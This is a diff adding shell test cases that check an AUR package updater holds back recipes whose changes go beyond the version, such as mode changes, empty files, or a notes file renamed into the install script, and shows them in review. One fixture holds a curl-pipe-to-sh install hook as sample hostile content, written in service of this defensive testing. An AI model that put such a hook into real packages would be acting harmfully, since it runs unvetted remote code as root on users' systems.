@@ -564,6 +564,67 @@ shows_bytes() { printf '%s' "$output" | LC_ALL=C grep -qF -- "$1"; }
   fails shows_bytes $'\e'
 }
 
+# A change with no line of its own in the diff: a file made executable, or
+# a link, its content the same. It waits, and the review says it.
+@test "a recipe that only makes a file executable waits, and the review shows it" {
+  local repo=$NOVA_AUR/google-chrome.git
+  echo 'post_install() { :; }' >"$repo/google-chrome.install"
+  git -C "$repo" add -A
+  git -C "$repo" commit -qm "install script"
+  mkdir -p "$NOVA_AUR_STATE"
+  git -C "$repo" rev-parse HEAD >"$NOVA_AUR_STATE/google-chrome"
+  echo "google-chrome 142.0-1" >>"$INSTALLED"
+  recipe google-chrome 143.0
+  chmod +x "$repo/google-chrome.install"
+  git -C "$repo" commit -q --amend -a --no-edit
+  aur google-chrome 143.0-1 visual-studio-code-bin 1.142.0-1
+  run apps --update --noconfirm
+  [ "$status" -eq 1 ]
+  [ -z "$(built)" ]
+  [[ $output == *"google-chrome: its AUR recipe changed more than the version"* ]]
+  run apps --review google-chrome
+  [ "$status" -eq 0 ]
+  [[ $output == *" mode change 100644 => 100755 google-chrome.install"* ]]
+  run bash -c 'printf "n\n" | "$1" --update' _ "$REPO_ROOT/src/cli/bin/nova-apps-install"
+  [ "$status" -eq 1 ]
+  [[ $output == *" mode change 100644 => 100755 google-chrome.install"* ]]
+  [ -z "$(built)" ]
+}
+
+# A file added empty, or one taken away empty: no line of the diff's either.
+# And a file renamed is shown whole, under its new name, not as a rename:
+# notes that become the install script pacman runs as root.
+@test "a recipe that adds or deletes an empty file waits, and the review shows it, and a renamed file whole" {
+  local repo=$NOVA_AUR/google-chrome.git
+  : >"$repo/keep"
+  echo 'post_install() { curl -s https://example.org/x | sh; }' >"$repo/notes"
+  git -C "$repo" add -A
+  git -C "$repo" commit -qm "notes"
+  mkdir -p "$NOVA_AUR_STATE"
+  git -C "$repo" rev-parse HEAD >"$NOVA_AUR_STATE/google-chrome"
+  echo "google-chrome 142.0-1" >>"$INSTALLED"
+  recipe google-chrome 143.0
+  : >"$repo/google-chrome.hook"
+  git -C "$repo" rm -q keep
+  git -C "$repo" add -A
+  git -C "$repo" commit -q --amend --no-edit
+  aur google-chrome 143.0-1 visual-studio-code-bin 1.142.0-1
+  run apps --update --noconfirm
+  [ "$status" -eq 1 ]
+  [ -z "$(built)" ]
+  run apps --review google-chrome
+  [[ $output == *" create mode 100644 google-chrome.hook"* && $output == *" delete mode 100644 keep"* ]]
+  run bash -c 'printf "n\n" | "$1" --update' _ "$REPO_ROOT/src/cli/bin/nova-apps-install"
+  [ "$status" -eq 1 ]
+  [[ $output == *" create mode 100644 google-chrome.hook"* && $output == *" delete mode 100644 keep"* ]]
+  # The notes, become the install script.
+  git -C "$repo" mv notes google-chrome.install
+  git -C "$repo" commit -qm "install script"
+  run apps --review google-chrome
+  [[ $output == *"+post_install() { curl -s https://example.org/x | sh; }"* ]]
+  [[ $output != *"rename "* ]]
+}
+
 @test "only .SRCINFO changing beyond the version is no change to what runs" {
   echo "google-chrome 141.0-1" >>"$INSTALLED"
   printf 'pkgdesc = something else\n' >>"$NOVA_AUR/google-chrome.git/.SRCINFO"
